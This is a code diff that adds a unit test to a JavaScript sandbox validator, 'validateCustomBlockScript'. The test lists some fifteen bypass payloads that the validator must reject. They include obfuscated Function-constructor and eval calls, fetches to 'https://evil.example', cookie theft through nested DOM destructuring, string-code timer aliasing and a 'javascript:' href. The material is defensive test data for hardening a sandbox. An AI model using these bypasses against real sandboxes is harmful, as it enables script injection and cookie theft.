@@ -277,4 +277,47 @@ describe('validateCustomBlockScript', () => {
       }`).ok,
     ).toBe(true);
   });
+
+  it('rejects B-1 AST sandbox bypasses (function bracket, defaultView/self destructuring, nested DOM destructuring, timer aliasing, logical assignments)', () => {
+    const bypasses = [
+      // 1. Dynamic bracket access on arbitrary function value (join-folded & runtime dynamic)
+      `export function init() { const f = () => {}; const k = ['con','structor'].join(''); f[k]('return fetch')()('https://evil.example'); }`,
+      `export function init({ params }) { const f = () => {}; return f[params.k]('return 1')(); }`,
+      `export function init({ params }) { const f = () => {}; const F = f[params.k]; return F('return 1')(); }`,
+      // 2. Destructuring defaultView off document, string-key self off window, passing window.self
+      `export function init() { const { defaultView: w } = document; w[['e','v','a','l'].join('')]('1'); }`,
+      `export function init() { const { "self": w } = window; w[['f','e','t','c','h'].join('')]('https://evil.example'); }`,
+      `export function init() { const run = (g) => g[['f','e','t','c','h'].join('')]('https://evil.example'); run(window.self); }`,
+      // 3. Nested destructuring off DOM/document receivers (declaration & assignment)
+      `export function init({ root }) { const { ownerDocument: { "cookie": c } } = root; return c; }`,
+      `export function init({ root }) { const { ownerDocument: { defaultView: { "fetch": f } } } = root; return f('https://evil.example'); }`,
+      `export function init({ root }) { let c; ({ ownerDocument: { cookie: c } } = root); return c; }`,
+      // 4. Aliasing setTimeout / setInterval before calling with string
+      `export function init() { const st = window.setTimeout; st('alert(1)', 0); }`,
+      `export function init() { const si = window.setInterval; si('alert(1)', 0); }`,
+      `export function init() { const st = setTimeout; st('alert(1)', 0); }`,
+      // 5. Logical / compound assignments to DOM properties
+      `export function init({ root }) { root.onclick ??= () => {}; }`,
+      `export function init({ root }) { const a = root.querySelector('a'); a.href ||= 'javascript:alert(1)'; }`,
+      `export function init({ root }) { root.innerHTML += '<b>x</b>'; }`,
+    ];
+
+    for (const source of bypasses) {
+      const result = validateCustomBlockScript(source);
+      expect(result.ok, source).toBe(false);
+    }
+
+    // Legitimate array indexing and direct function-callback timers remain allowed
+    expectAllowed(`export function init({ root, inputs }) {
+      const items = Array.isArray(inputs.items) ? inputs.items : [];
+      for (let i = 0; i < items.length; i += 1) {
+        const entry = items[i];
+        root.dataset.last = String(entry ?? '');
+      }
+      const tick = () => { root.dataset.tick = '1'; };
+      setTimeout(tick, 10);
+      window.setTimeout(() => { root.dataset.done = '1'; }, 20);
+      window.setInterval(tick, 100);
+    }`);
+  });
 });
